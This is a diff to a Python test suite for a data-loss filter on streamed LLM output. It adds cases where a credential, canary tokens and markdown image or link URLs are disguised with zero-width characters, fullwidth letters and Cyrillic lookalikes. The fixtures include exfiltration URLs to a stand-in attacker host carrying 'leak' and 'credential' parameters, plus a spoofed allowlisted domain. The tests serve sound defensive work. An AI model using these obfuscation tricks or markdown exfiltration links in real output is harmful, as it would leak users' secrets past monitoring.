@@ -1799,9 +1799,22 @@ def test_sse_egress_blocks_canary_secret_and_markdown_exfil_url() -> None:
     exfil_img_url = "https://evil.exfil.example/pixel.png?leak=topsecret"
     exfil_link_url = "https://evil.exfil.example/collect?data=credential"
     allowed_img_url = "https://cdn.arkhe.gov.br/logo.png"
+    obfuscated_secret_zwsp = "AK\u200bIA\u2800IOSF\u3164ODNN7EXAMPLE"
+    obfuscated_secret_fullwidth = (
+        "\uff21\uff2b\uff29\uff21\uff29\uff2f\uff33\uff26\uff2f\uff24"
+        "\uff2e\uff2e\uff17\uff25\uff38\uff21\uff2d\uff30\uff2c\uff25"
+    )
+    obfuscated_secret_cyrillic = "\u0410\u041a\u0406\u0410IOSFODNN7EXAMPLE"
     obfuscated_secret = "\u0410KI\u200bAIOSFODNN7EXAMPLE"
+    obfuscated_canary_cyrillic = (
+        "\u0410R\u041a\u041d\u0415\u200b_\u0421\u0410N\u0410RY\u2800_SSE\u3164_9911"
+    )
     obfuscated_canary = "\u0410RKHE\u2800_CANARY\u3164_SSE_9911"
-    obfuscated_custom_canary = "\uff28\uff2f\uff2e\uff25\uff39\uff30\uff2f\uff34\uff3fSSE\u2060_TOKEN\u00ad_42"
+    obfuscated_custom_canary_cyrillic = "H\u041eNEY\u0420\u041eT\u200b_SSE\u3164_TOKEN_42"
+    obfuscated_custom_canary = (
+        "\uff28\uff2f\uff2e\uff25\uff39\uff30\uff2f\uff34\uff3fSSE\u2060_TOKEN\u00ad_42"
+    )
+    obfuscated_exfil_img_url = "https\u200b://evil\u2800.exfil.example/pixel.png?leak=topsecret"
     obfuscated_exfil_img = "\uff01\uff3bpixel\uff3d\uff08https://\u0435vil\u200b.exfil.example/pixel.png?leak=topsecret\uff09"
     obfuscated_exfil_link = "[relatorio](https://evil\u2800.exfil.example/collect?data=credential)"
     spoofed_allowlist_img = "![logo](https://cdn.\u0430rkhe.gov.br/logo.png)"
@@ -1810,8 +1823,20 @@ def test_sse_egress_blocks_canary_secret_and_markdown_exfil_url() -> None:
         body = json.loads(request.content.decode("utf-8"))
         if request.url.path == "/v1/chat/completions":
             prompt = body["messages"][0]["content"]
-            if "case:secret_unicode" in prompt:
+            if "case:secret_zwsp" in prompt:
+                tokens = ["Chave ofuscada: ", obfuscated_secret_zwsp, " fim."]
+            elif "case:secret_fullwidth" in prompt:
+                tokens = ["Chave fullwidth: ", obfuscated_secret_fullwidth, " fim."]
+            elif "case:secret_cyrillic" in prompt:
+                tokens = ["Chave cirilica: ", obfuscated_secret_cyrillic, " fim."]
+            elif "case:secret_unicode" in prompt:
                 tokens = ["Chave vazada: ", obfuscated_secret, " fim."]
+            elif "case:canary_cyrillic" in prompt:
+                tokens = ["Marcador ", obfuscated_canary_cyrillic, " interno."]
+            elif "case:custom_canary_cyrillic" in prompt:
+                tokens = ["Token ", obfuscated_custom_canary_cyrillic, " reservado."]
+            elif "case:markdown_img_url_unicode" in prompt:
+                tokens = ["Veja ", f"![pixel]({obfuscated_exfil_img_url})", "."]
             elif "case:secret" in prompt:
                 tokens = ["Chave vazada: ", secret_value, " fim."]
             elif "case:canary_unicode" in prompt:
@@ -1904,6 +1929,36 @@ def test_sse_egress_blocks_canary_secret_and_markdown_exfil_url() -> None:
                     DlpViolationReason.MARKDOWN_EXFIL_URL,
                 ),
                 ("case:markdown_link", exfil_link_url, DlpViolationReason.MARKDOWN_EXFIL_URL),
+                (
+                    "case:secret_zwsp",
+                    obfuscated_secret_zwsp,
+                    DlpViolationReason.CREDENTIAL_DETECTED,
+                ),
+                (
+                    "case:secret_fullwidth",
+                    obfuscated_secret_fullwidth,
+                    DlpViolationReason.CREDENTIAL_DETECTED,
+                ),
+                (
+                    "case:secret_cyrillic",
+                    obfuscated_secret_cyrillic,
+                    DlpViolationReason.CREDENTIAL_DETECTED,
+                ),
+                (
+                    "case:canary_cyrillic",
+                    obfuscated_canary_cyrillic,
+                    DlpViolationReason.CANARY_TOKEN_DETECTED,
+                ),
+                (
+                    "case:custom_canary_cyrillic",
+                    obfuscated_custom_canary_cyrillic,
+                    DlpViolationReason.CANARY_TOKEN_DETECTED,
+                ),
+                (
+                    "case:markdown_img_url_unicode",
+                    obfuscated_exfil_img_url,
+                    DlpViolationReason.MARKDOWN_EXFIL_URL,
+                ),
                 (
                     "case:markdown_link_unicode",
                     obfuscated_exfil_link,
